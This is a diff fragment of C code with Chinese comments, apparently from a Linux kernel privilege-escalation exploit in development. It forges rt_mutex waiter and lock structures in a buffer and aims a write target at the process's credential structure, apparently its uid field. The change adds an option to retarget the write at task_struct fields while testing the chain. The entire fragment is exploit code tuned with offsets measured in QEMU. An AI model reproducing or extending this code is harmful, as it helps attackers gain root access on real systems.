@@ -2419,7 +2419,12 @@ static void stamp_waiter(void)
         uint64_t _bufa = g_stack_base + 0x3c60UL;
         uint64_t _Xa   = _bufa + 0x30UL;
         uint64_t _lk   = _bufa + 0xD8UL;   /* ★A437: mirror 放在 waiter(0x80..0xD0) 之后，避开 family@0x08 与 waiter 字段 */
-        uint64_t _pc4  = ((uint64_t)g_my_cred + 4ULL - 8ULL) | (getenv("G12_MC_BLACK") ? 1ULL : 0ULL);
+        uint64_t _pc4;
+        if (getenv("G12_MC_TASKREL"))   /* ★A455: 用 task 字段做靶（comm 等），先验证链路能否干净跑完 */
+            _pc4 = ((uint64_t)g_task + (uint64_t)strtoull(getenv("G12_MC_TASKREL"), NULL, 0)) - 8ULL;
+        else
+            _pc4 = ((uint64_t)g_my_cred + 4ULL - 8ULL);
+        _pc4 |= (getenv("G12_MC_BLACK") ? 1ULL : 0ULL);
         /* ---- mirror @ buf+0xB0：真实偏移（A437，QEMU ptype 实测）
          *   wait_lock@+0x00  rb_root.rb_node@+0x08  rb_leftmost@+0x10  owner@+0x18 */
         *(uint64_t *)(buf + 0xD8) = 0;          /* wait_lock */
